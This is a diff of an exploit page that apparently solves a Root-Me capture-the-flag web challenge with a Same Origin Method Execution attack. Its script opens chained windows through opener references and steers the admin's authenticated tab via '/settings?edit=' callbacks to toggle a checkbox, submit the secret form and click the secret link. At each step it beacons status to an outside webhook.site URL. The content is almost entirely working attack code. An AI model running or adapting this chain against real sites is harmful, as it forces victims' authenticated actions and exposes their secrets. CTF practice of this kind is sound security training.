@@ -5,19 +5,61 @@
   var qs = new URLSearchParams(location.search);
   var role = qs.get('role');
   var base = 'http://challenge01.root-me.org:58010';
-  if (role === 'win1') {
-    // Runs AFTER becoming same-origin with the admin's tab.
-    // Wait for the admin tab to finish loading /profile, then hijack
-    // the secret anchor's click() via the opener reference (SOME attack).
+  var beacon = 'https://webhook.site/27f6ad7b-1911-4772-ab1b-723414bfe140';
+  var here = location.pathname; // works for both root.html-style path and /explo/a.html
+
+  function ping(tag) {
+    try { new Image().src = beacon + '?s=' + encodeURIComponent(tag) + '&t=' + Date.now(); } catch (e) {}
+  }
+
+  if (role === 'step1') {
+    // Toggle the admin's own isLink checkbox ON (via opener = tabA, once same-origin).
     setTimeout(function () {
+      ping('step1-firing');
+      document.location = base + '/settings?edit=opener.editSecret.isLink.click';
+    }, 1800);
+
+  } else if (role === 'step2') {
+    // Submit the admin's own secret-edit form (persists isLink=true, keeps secret text unchanged).
+    setTimeout(function () {
+      ping('step2-firing');
+      document.location = base + '/settings?edit=opener.editSecret.submit';
+    }, 2800);
+
+  } else if (role === 'step3') {
+    // Click the now-real secret <a> on /profile (opener = tabA, navigated there by ROOT at ~4.2s).
+    setTimeout(function () {
+      ping('step3-firing');
       document.location = base +
         '/settings?edit=opener.document.body.lastElementChild.lastElementChild.lastElementChild.click';
-    }, 2500);
+    }, 5400);
+
+  } else if (role === 'tabA') {
+    // This window will become the admin's authenticated tab.
+    // Open the three helper windows now, while still same-origin as ROOT (their opener becomes tabA).
+    ping('tabA-script-running');
+    window.open(here + '?role=step1', '_blank');
+    window.open(here + '?role=step2', '_blank');
+    window.open(here + '?role=step3', '_blank');
+    ping('tabA-helpers-opened');
+    // Do NOT navigate self here — ROOT drives tabA's navigations directly via its window reference,
+    // which works cross-origin and doesn't depend on tabA's own script surviving navigation.
+
   } else {
-    // MAIN: open WIN1 (stays on our own origin for now), then navigate
-    // ourselves (MAIN) to the admin's authenticated target page.
-    window.open(location.pathname + '?role=win1', '_blank');
-    document.location = base + '/profile';
+    // ROOT: never navigates itself. Opens tabA, then drives tabA's navigation timeline directly.
+    ping('root-loaded');
+    var tabA = window.open(here + '?role=tabA', '_blank');
+    ping('root-opened-tabA:' + (tabA ? 'ok' : 'blocked'));
+
+    setTimeout(function () {
+      ping('root-nav-tabA-to-settings');
+      if (tabA) { tabA.location = base + '/settings'; }
+    }, 600);
+
+    setTimeout(function () {
+      ping('root-nav-tabA-to-profile');
+      if (tabA) { tabA.location = base + '/profile'; }
+    }, 4200);
   }
 </script>
 </body>
